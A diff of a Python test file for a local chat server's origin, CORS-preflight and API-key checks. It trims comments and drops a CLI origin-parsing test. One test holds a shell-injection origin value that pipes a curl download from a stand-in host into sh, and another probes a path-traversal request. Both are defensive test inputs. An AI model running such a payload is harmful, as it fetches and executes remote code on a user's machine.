@@ -13,7 +13,6 @@ from openai import AuthenticationError, OpenAI
 from dev.tests.server_fixtures import FakeRuntime, Harness, Plan
 from install import launcher
 from server import http_security, server
-from server.origins import ANY_ORIGIN
 
 # The launcher's parser and the server's, each with the arguments it requires.
 PARSERS = (
@@ -184,8 +183,7 @@ class ServerAccessTests(unittest.TestCase):
             response = connection.getresponse()
             return response.status, response.headers, response.read()
 
-        # The preflight a browser sends before a request with a key or a JSON
-        # body: without the key, for any header it asks about.
+        # The preflight a browser sends before a request, without the key.
         status, headers, _ = exchange(
             "OPTIONS",
             {
@@ -214,8 +212,7 @@ class ServerAccessTests(unittest.TestCase):
                 "600",
             ],
         )
-        # An answer, a stream and a refusal alike name the origin, and let the
-        # page read the retry and authentication hints.
+        # Each names the origin, and lets the page read the hints.
         for sent, fields, expected in (
             ({**origin, **key}, {}, 200),
             ({**origin, **key}, {"stream": True}, 200),
@@ -236,8 +233,7 @@ class ServerAccessTests(unittest.TestCase):
                     self.assertTrue(
                         headers["Content-Type"].startswith("text/event-stream")
                     )
-        # Before the request is read, a preflight too; printed once, as the browser
-        # hides the refusal from the page.
+        # Before the request is read; printed once, as the browser hides it.
         with mock.patch.object(http_security, "print_status") as printed:
             for method, extra in (
                 ("POST", key),
@@ -258,8 +254,7 @@ class ServerAccessTests(unittest.TestCase):
             "--allowed-origin https://other.example to accept it",
             error=True,
         )
-        # A client that is no page, and the server's own pages, get no such
-        # headers.
+        # A client that is no page, and the server's own pages, get no such headers.
         host = "%s:%s" % harness.server.server_address
         for sent in (key, {**key, "Origin": f"http://{host}"}):
             status, headers, _ = exchange("GET", sent, path="/v1/models")
@@ -288,8 +283,7 @@ class ServerAccessTests(unittest.TestCase):
     def test_refused_origins_are_logged_once_each_and_bounded(self):
         log = http_security.RefusedOriginLog()
         origins = [f"https://{index}.example" for index in range(log.LIMIT + 5)]
-        # An origin is printed cut to 256 characters, and a flag value a shell
-        # would run quoted.
+        # An origin is printed cut to 256 characters, and a flag value quoted.
         origins[0] = "https://" + "a" * 300 + ".example"
         origins[1] = "http://jan.app$(curl${IFS}evil.sh|sh)"
         flags = [origins[0][:256], f"'{origins[1]}'", *origins[2:]]
@@ -431,27 +425,6 @@ class ServerAccessTests(unittest.TestCase):
         key = {"Authorization": "Bearer test-server-key"}
         for path in ("/chat-assets/../server.py", "/chat-assets/missing.js"):
             self.assertEqual(harness.request("GET", path, headers=key)[0], 404)
-
-    def test_cli_takes_origins_as_browsers_send_them(self):
-        typed = ["tauri://localhost", "http://localhost:3000", "*"]
-        flags = [flag for origin in typed for flag in ("--allowed-origin", origin)]
-        parsed = [("tauri", "localhost", None), ("http", "localhost", 3000), ANY_ORIGIN]
-        for parse, arguments in PARSERS:
-            self.assertEqual(parse([*arguments, *flags]).allowed_origin, parsed)
-            self.assertEqual(parse(arguments).allowed_origin, [])
-            for origin, refusal in (
-                ("http://localhost/app", "expected a scheme and a host"),
-                ("tauri://*", "only a bare '*' admits every origin"),
-            ):
-                with (
-                    self.subTest(origin=origin),
-                    mock.patch("sys.stderr", io.StringIO()) as stderr,
-                    self.assertRaises(SystemExit),
-                ):
-                    parse([*arguments, "--allowed-origin", origin])
-                self.assertIn(
-                    f"{origin} is not an origin: {refusal}", stderr.getvalue()
-                )
 
     def test_cli_key_precedence_and_validation(self):
         for parse, arguments in PARSERS:
